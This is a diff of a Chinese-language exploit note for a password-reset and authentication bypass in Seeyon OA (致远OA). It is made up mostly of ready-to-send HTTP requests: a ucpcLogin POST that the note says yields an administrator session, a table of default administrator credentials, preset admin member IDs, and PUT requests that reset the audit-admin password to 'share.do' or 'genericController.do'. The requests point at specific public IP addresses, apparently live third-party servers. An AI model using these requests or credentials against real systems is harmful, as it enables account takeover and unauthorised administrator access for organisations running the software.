@@ -1,36 +1,79 @@
 ## 致远OA-ucpcLogin密码重置漏洞
 
-
-
-```
-/**     * 系统管理员预置ID     * @deprecated 角色角色化后，废弃不再使用     */
- public static final Long SYSTEM_ADMIN_ID = -7273032013234748168L;
-/**     * 审计管理员预置ID     * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除
-*/    public static final Long AUDIT_ADMIN_ID = -4401606663639775639L;
-/**     * 集团管理员预置ID     * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除     */
-  public static final Long GROUP_ADMIN_ID = 5725175934914479521L;
-```
-
-构造根据预制id数据包获取登录名
+>返回的jsessionid是管理员session，可以直接用
 
 ```
-PUT /seeyon/rest/orgMember/-7273032013234748168/password/share.do HTTP/1.1
-Host: {{Hostname}}
-User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:123.0) Gecko/20100101 Firefox/123.0
-Accept: */*
-Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
-Accept-Encoding: gzip, deflate, br
+POST /seeyon/rest/authentication/ucpcLogin HTTP/1.1
+Host: 59.50.39.140:8089
+Content-Length: 71
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
 Connection: close
-Cookie: JSESSIONID=3891CB3E3CA435C599001E4F03A335B0; loginPageURL=
+
+UserAgentFrom=xx&login_username=audit-admin&login_password=seeyon123456
 ```
 
-![image](images/efqKBc5cf82fe-e0ac-413c-9dc7-b2a0f9e15e9c)
+![[CleanShot2024-09-21at19.43.24@2x.png]]
 
-## 构造数据包更改密码
+>可利用的默认用户和密码
 
 ```
-POST /seeyon/rest/authentication/ucpcLogin?login_username=system&login_password=share.do&ticket= 
+系统管理员：system/system  
+集团管理员(A8-v5集团版) group-admin/123456  
+单位管理员(A8-V5企业版) admin1/admin123456  
+审计管理员(所有版本) audit-admin/seeyon123456
 ```
-![image](images/MAHb16b5f019d-6a30-42d7-9f8b-787a072b5848)
 
-![image](images/9Iv0c05232b2a-c6a5-41ef-b695-0714a28f567e)
+>或发送put请求修改系统存在的默认账号密码，会将密码改为share.do或genericController.do
+
+
+```
+/**
+     * 系统管理员预置ID
+     * @deprecated 角色角色化后，废弃不再使用
+     */
+    public static final Long SYSTEM_ADMIN_ID = -7273032013234748168L;
+    /**
+     * 审计管理员预置ID
+     * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除
+     */
+    public static final Long AUDIT_ADMIN_ID = -4401606663639775639L;
+    /**
+     * 集团管理员预置ID
+     * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除
+     */
+    public static final Long GROUP_ADMIN_ID = 5725175934914479521L;
+
+
+seeyon-guest -6964000252392685202
+system -7273032013234748168
+audit-admin -4401606663639775639
+group-admin 5725175934914479521
+```
+
+![[CleanShot2024-09-21at19.45.16@2x.png]]
+
+```
+PUT /seeyon/rest/orgMember/-4401606663639775639/password/share.do HTTP/1.1
+Host: 120.196.182.12:8181
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Accept-Encoding: gzip, deflate, br
+Accept-Language: zh-CN,zh;q=0.9
+Connection: close
+```
+
+```
+PUT /seeyon/rest/orgMember/-4401606663639775639/password/genericController.do HTTP/1.1
+Host: 120.196.182.12:8181
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Accept-Encoding: gzip, deflate, br
+Accept-Language: zh-CN,zh;q=0.9
+Connection: close
+```
+
